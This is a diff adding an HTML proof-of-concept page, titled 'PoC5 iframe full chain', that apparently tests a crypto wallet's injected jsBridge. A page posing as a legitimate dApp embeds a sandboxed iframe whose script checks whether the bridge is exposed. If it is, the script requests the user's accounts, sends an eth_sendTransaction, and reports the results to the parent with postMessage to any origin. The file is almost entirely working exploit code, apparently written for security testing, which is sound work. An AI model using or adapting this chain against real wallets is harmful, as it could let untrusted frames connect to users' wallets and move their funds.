@@ -1,0 +1,21 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC5 iframe full chain</title></head><body>
+<h3>Legit dApp (top)</h3>
+<iframe id="f" sandbox="allow-scripts" style="width:100%;height:200px;border:2px solid #333"></iframe>
+<pre id="out"></pre>
+<script>
+const out=document.getElementById('out');
+function log(s){out.textContent+=s+"\n";}
+log("TOP origin="+location.origin+" bridge="+(typeof window.jsBridge));
+const fd = `<html><body style="font:12px monospace"><div id="o"></div><script>
+ function send(o){parent.postMessage(JSON.stringify(o),"*")}
+ function L(s){document.getElementById("o").textContent+=s+"\\n";send({s:s})}
+ L("FRAME origin="+location.origin+" bridge="+(typeof window.jsBridge));
+ if(typeof window.jsBridge!=="undefined"){
+   L("connect");
+   window.jsBridge.postEvmMessage(JSON.stringify({id:500,jsonrpc:"2.0",method:"eth_requestAccounts",params:[]}));
+   setTimeout(()=>{ L("tx"); window.jsBridge.postEvmMessage(JSON.stringify({id:501,jsonrpc:"2.0",method:"eth_sendTransaction",params:[{from:"0xB849E24167c39F2e78c632E556ad5A7323721ff8",to:"0x1111111111111111111111111111111111111111",value:"0x0"}]})); },4000);
+ }
+<\/script></body></html>`;
+document.getElementById('f').srcdoc=fd;
+window.addEventListener("message",e=>{try{log("F> "+JSON.parse(e.data).s)}catch(_){log("F> "+e.data)}});
+</script></body></html>
